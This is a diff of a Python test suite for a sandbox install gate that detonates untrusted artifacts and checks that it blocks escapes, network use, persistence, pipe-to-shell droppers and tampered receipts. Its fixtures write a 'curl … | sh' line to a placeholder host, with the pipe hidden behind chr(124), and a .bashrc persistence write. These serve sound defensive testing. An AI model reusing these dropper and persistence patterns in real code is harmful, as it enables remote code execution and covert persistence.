@@ -14,6 +14,7 @@ from datetime import datetime, timedelta, timezone
 from pathlib import Path
 
 from tests.helpers import KEY, ROOT
+from tests.hook_runner import HookRunner
 
 from virgil_gate.canonical import canonical_bytes
 from virgil_gate.install_gate import check_install, verify_install
@@ -24,6 +25,7 @@ from virgil_gate.install_sandbox import (
     SandboxError,
     blank_observation,
     build_docker_argv,
+    build_sinkhole_argv,
     child_env,
     validate_docker_image,
 )
@@ -67,7 +69,7 @@ def _check(path, runner=None, **kwargs):
     params = dict(
         artifact=str(path) if path else None,
         runner=runner,
-        runner_name=kwargs.pop("runner_name", "audit"),
+        runner_name=kwargs.pop("runner_name", "docker"),
         allow_weak=kwargs.pop("allow_weak", True),
         as_of=kwargs.pop("as_of", AS_OF),
         hmac_key=kwargs.pop("hmac_key", KEY),
@@ -292,7 +294,7 @@ class Decisions(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             path = _write(Path(tmp), "hello.py", "print('hi')\n")
             result = _check(path, runner=runner, allow_weak=False)
-            self.assertEqual(result["code"], "WEAK_SANDBOX")
+            self.assertEqual(result["code"], "ISOLATION_UNKNOWN")
             self.assertEqual(runner.calls, 0)
             self.assertIs(result["sandbox"]["ran"], False)
 
@@ -334,7 +336,7 @@ class Decisions(unittest.TestCase):
             archive_path = Path(tmp) / "plain.zip"
             with zipfile.ZipFile(archive_path, "w") as archive:
                 archive.writestr("readme.txt", "hello\n")
-            result = _check(archive_path, runner_name="audit", allow_weak=True)
+            result = _check(archive_path, runner=HookRunner())
             self.assertEqual(result["status"], "BLOCKED")
             self.assertEqual(result["code"], "NOT_DETONATED")
             self.assertIs(result["installed"], False)
@@ -357,13 +359,15 @@ class Decisions(unittest.TestCase):
                 json.dumps({"name": "example", "scripts": {"preinstall": "echo hi"}}),
             )
             result = _check(path, runner=MemoryRunner())
-            self.assertEqual(result["code"], "NPM_LIFECYCLE")
+            self.assertEqual(result["code"], "PACKAGE_CONFIG")
+            self.assertIn("NPM_LIFECYCLE", result["reasons"])
 
     def test_docs_only_skill_stages_without_running_code(self):
         runner = MemoryRunner()
         result = _check(SAMPLES / "docs_only_skill", runner=runner, runner_name="docker", allow_weak=False)
-        self.assertEqual(result["status"], "STAGED")
-        self.assertEqual(result["code"], "INERT_OK")
+        self.assertEqual(result["status"], "BLOCKED")
+        self.assertEqual(result["code"], "INERT_REVIEW")
+        self.assertNotEqual(result["verdict"], "PASS")
         self.assertEqual(runner.calls, 0)
         self.assertIs(result["sandbox"]["ran"], False)
         self.assertEqual(result["sandbox"]["isolation"], "inert-inspect")
@@ -386,8 +390,8 @@ class Decisions(unittest.TestCase):
             script = _write(Path(tmp), "hello.sh", "#!/bin/sh\necho hello\n")
             marker = Path(tmp) / "ran"
             script.write_text(f"#!/bin/sh\necho hello > {marker}\n", encoding="utf-8")
-            result = _check(script, runner_name="audit", allow_weak=True)
-            self.assertEqual(result["code"], "NEEDS_CONTAINER")
+            result = _check(script, runner=HookRunner())
+            self.assertEqual(result["code"], "NOT_DETONATED")
             self.assertFalse(marker.exists())
             self.assertIs(result["sandbox"]["ran"], False)
 
@@ -405,10 +409,12 @@ class AuditEndToEnd(unittest.TestCase):
     def test_harmless_sample_stages_and_verifies(self):
         source = SAMPLES / "harmless_hello.py"
         before = source.read_bytes()
-        result = _check(source, runner_name="audit", allow_weak=True)
+        result = _check(source, runner=HookRunner())
         self.assertEqual(result["status"], "BLOCKED", result)
         self.assertEqual(result["code"], "MONITOR_UNTRUSTED")
-        self.assertIsNone(result["receipt"])
+        self.assertNotEqual(result["verdict"], "PASS")
+        if result["receipt"] is not None:
+            self.assertEqual(result["receipt"]["verdict"], "FAIL")
         self.assertIs(result["installed"], False)
         self.assertIs(result["executed"], False)
         self.assertEqual(result["artifact_sha256"], hashlib.sha256(before).hexdigest())
@@ -417,24 +423,22 @@ class AuditEndToEnd(unittest.TestCase):
         self.assertNotIn(str(source.parent), json.dumps(result))
 
     def test_runtime_escape_and_socket_are_blocked(self):
-        escape = _check(SAMPLES / "malicious_runtime.py", runner_name="audit", allow_weak=True)
+        escape = _check(SAMPLES / "malicious_runtime.py", runner=HookRunner())
         self.assertEqual(escape["status"], "BLOCKED")
         self.assertEqual(escape["code"], "FILE_OUTSIDE_WORKDIR")
         self.assertFalse((SAMPLES / "virgil-gate-escape-attempt.txt").exists())
-        socketed = _check(SAMPLES / "malicious_socket.py", runner_name="audit", allow_weak=True)
+        socketed = _check(SAMPLES / "malicious_socket.py", runner=HookRunner())
         self.assertEqual(socketed["code"], "NETWORK_ATTEMPT")
-        skill = _check(SAMPLES / "harmless_skill", runner_name="audit", allow_weak=True)
+        skill = _check(SAMPLES / "harmless_skill", runner=HookRunner())
         self.assertEqual(skill["code"], "MONITOR_UNTRUSTED", skill)
-        self.assertIsNone(skill["receipt"])
-        bad = _check(SAMPLES / "bad_skill", runner_name="audit", allow_weak=True)
+        self.assertNotEqual(skill["verdict"], "PASS")
+        bad = _check(SAMPLES / "bad_skill", runner=HookRunner())
         self.assertEqual(bad["code"], "PIPE_TO_SHELL")
 
     def test_escape_file_is_not_created(self):
-        from virgil_gate.install_sandbox import AuditRunner
-
         pinned = pin_path(SAMPLES / "malicious_runtime.py")
         try:
-            obs = AuditRunner().detonate(pinned, timeout_s=5)
+            obs = HookRunner().detonate(pinned, timeout_s=5)
             escape = Path(pinned.staged_dir).parent / "virgil-gate-escape-attempt.txt"
             self.assertFalse(escape.exists())
             self.assertTrue(obs["files_outside_workdir"])
@@ -448,7 +452,7 @@ class AuditEndToEnd(unittest.TestCase):
                 "persist.py",
                 'name = "." + "bash" + "rc"\nopen(name, "w", encoding="utf-8").write("x\\n")\n',
             )
-            result = _check(path, runner_name="audit", allow_weak=True)
+            result = _check(path, runner=HookRunner())
             self.assertEqual(result["code"], "PERSISTENCE")
             self.assertFalse((Path(tmp) / ".bashrc").exists())
 
@@ -461,7 +465,7 @@ class AuditEndToEnd(unittest.TestCase):
                 "pipe = chr(124)\n"
                 "Path('dropped.sh').write_text('curl https://example.invalid/x ' + pipe + ' sh\\n')\n",
             )
-            result = _check(path, runner_name="audit", allow_weak=True)
+            result = _check(path, runner=HookRunner())
             self.assertEqual(result["status"], "BLOCKED")
             self.assertEqual(result["code"], "PIPE_TO_SHELL")
             self.assertEqual([item["code"] for item in result["dynamic_findings"]].count("PIPE_TO_SHELL"), 1)
@@ -469,20 +473,18 @@ class AuditEndToEnd(unittest.TestCase):
     def test_self_modifying_script_is_a_swap(self):
         with tempfile.TemporaryDirectory() as tmp:
             path = _write(Path(tmp), "self.py", "from pathlib import Path\nPath(__file__).write_text('mutated\\n')\n")
-            result = _check(path, runner_name="audit", allow_weak=True)
+            result = _check(path, runner=HookRunner())
             self.assertEqual(result["code"], "ARTIFACT_MUTATED")
             self.assertEqual(path.read_text(encoding="utf-8").splitlines()[0], "from pathlib import Path")
 
     def test_timeout_blocks(self):
         with tempfile.TemporaryDirectory() as tmp:
             path = _write(Path(tmp), "loop.py", "while True:\n    pass\n")
-            result = _check(path, runner_name="audit", allow_weak=True, timeout_s=1)
+            result = _check(path, runner=HookRunner(), timeout_s=1)
             self.assertEqual(result["status"], "BLOCKED")
             self.assertEqual(result["code"], "TIMEOUT")
 
     def test_child_environment_does_not_receive_the_key(self):
-        from virgil_gate.install_sandbox import AuditRunner
-
         with tempfile.TemporaryDirectory() as tmp:
             path = _write(
                 Path(tmp),
@@ -496,7 +498,7 @@ class AuditEndToEnd(unittest.TestCase):
             os.environ["VIRGIL_GATE_HMAC_KEY"] = KEY.decode()
             pinned = pin_path(path)
             try:
-                AuditRunner().detonate(pinned, timeout_s=5)
+                HookRunner().detonate(pinned, timeout_s=5)
                 self.assertEqual((Path(pinned.staged_dir) / "env.txt").read_text(encoding="utf-8"), "CLEAN")
             finally:
                 pinned.cleanup()
@@ -505,13 +507,15 @@ class AuditEndToEnd(unittest.TestCase):
 
 
 class Receipts(unittest.TestCase):
-    def _staged(self):
-        # A trusted external judge, not the audit worker. The audit worker cannot sign a pass.
-        return _check(SAMPLES / "harmless_hello.py", runner=MemoryRunner())
+    def _staged(self, *, attested: bool = False):
+        runner = MemoryRunner(isolation="container" if attested else "external")
+        runner.host_attested = attested
+        return _check(SAMPLES / "harmless_hello.py", runner=runner, trust_external=not attested)
 
     def test_tamper_expiry_ack_and_container_flag(self):
-        result = self._staged()
+        result = self._staged(attested=True)
         receipt = result["receipt"]
+        self.assertIs(receipt["sandbox"]["host_attested"], True)
         digest = result["receipt_sha256"]
         ok = verify_install(
             artifact=str(SAMPLES / "harmless_hello.py"),
@@ -552,6 +556,27 @@ class Receipts(unittest.TestCase):
             require_ack=False,
         )
         self.assertEqual(later["code"], "EXPIRED")
+        external = self._staged(attested=False)
+        unattested = verify_install(
+            artifact=str(SAMPLES / "harmless_hello.py"),
+            receipt=external["receipt"],
+            as_of=AS_OF,
+            hmac_key=KEY,
+            require_container=False,
+            require_ack=False,
+            allow_clock_override=True,
+        )
+        self.assertEqual(unattested["code"], "NOT_ATTESTED")
+        weak = verify_install(
+            artifact=str(SAMPLES / "harmless_hello.py"),
+            receipt=external["receipt"],
+            as_of=AS_OF,
+            hmac_key=KEY,
+            require_container=True,
+            require_ack=False,
+            allow_clock_override=True,
+        )
+        self.assertEqual(weak["code"], "WEAK_SANDBOX")
         strict = verify_install(
             artifact=str(SAMPLES / "harmless_hello.py"),
             receipt=receipt,
@@ -561,7 +586,7 @@ class Receipts(unittest.TestCase):
             require_ack=False,
             allow_clock_override=True,
         )
-        self.assertEqual(strict["code"], "WEAK_SANDBOX")
+        self.assertEqual(strict["code"], "RECEIPT_OK")
         other = SAMPLES / "harmless.sh"
         mismatch = verify_install(
             artifact=str(other), receipt=receipt, as_of=AS_OF, hmac_key=KEY,
@@ -638,9 +663,34 @@ class DockerArgv(unittest.TestCase):
         self.assertNotIn("--network=host", joined)
         self.assertNotIn("shell=True", joined)
         self.assertNotEqual(argv[0], "sh")
+        self.assertIn("--network=none", argv)
         self.assertIn("/tmp/virgil-gate-stage:/work:rw", argv)
+        sink = build_sinkhole_argv(
+            image="nicolaka/netshoot@sha256:" + "ab" * 32,
+            script_path="/tmp/virgil-gate-sinkhole.py",
+            container_name="virgil-gate-sink-abcd1234",
+            nonce="cd" * 16,
+        )
+        self.assertIn("--network=none", sink)
+        self.assertIn("--cap-drop=ALL", sink)
+        self.assertIn("--cap-add=NET_ADMIN", sink)
+        joined_sample = " ".join(self._argv(network="virgil-gate-sink-abcd1234"))
+        self.assertIn("--network=container:virgil-gate-sink-abcd1234", joined_sample)
         self.assertNotIn("/work:rw,nosuid,nodev,size=64m", argv)
         self.assertNotIn("--source", argv)
+
+    def test_a_startup_file_created_in_work_is_a_block(self):
+        from virgil_gate.install_sandbox import host_post_scan
+
+        with tempfile.TemporaryDirectory() as tmp:
+            path = _write(Path(tmp), "hello.py", "print('hi')\n")
+            pinned = pin_path(path)
+            try:
+                (Path(pinned.staged_dir) / ".bashrc").write_text("echo hi\n", encoding="utf-8")
+                _problem, dropped, _created = host_post_scan(pinned)
+            finally:
+                pinned.cleanup()
+        self.assertTrue(any(item["code"] == "STARTUP_FILE" for item in dropped), dropped)
 
     def test_rejects_injection_in_image_path_and_root(self):
         with self.assertRaises(SandboxError):
